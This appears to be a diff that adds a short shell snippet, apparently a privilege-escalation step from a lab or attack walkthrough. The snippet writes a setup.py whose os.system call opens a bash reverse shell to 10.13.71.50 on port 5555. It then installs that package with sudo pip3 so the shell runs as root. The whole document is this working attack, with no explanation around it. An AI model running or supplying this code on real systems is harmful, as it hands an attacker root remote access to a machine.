@@ -1,0 +1,8 @@
+TF=$(mktemp -d)
+cat > $TF/setup.py << 'EOF'
+from setuptools import setup
+import os
+os.system("bash -c 'bash -i >& /dev/tcp/10.13.71.50/5555 0>&1'")
+setup(name='privesc', version='1.0')
+EOF
+sudo /usr/bin/pip3 install $TF --break-system-packages
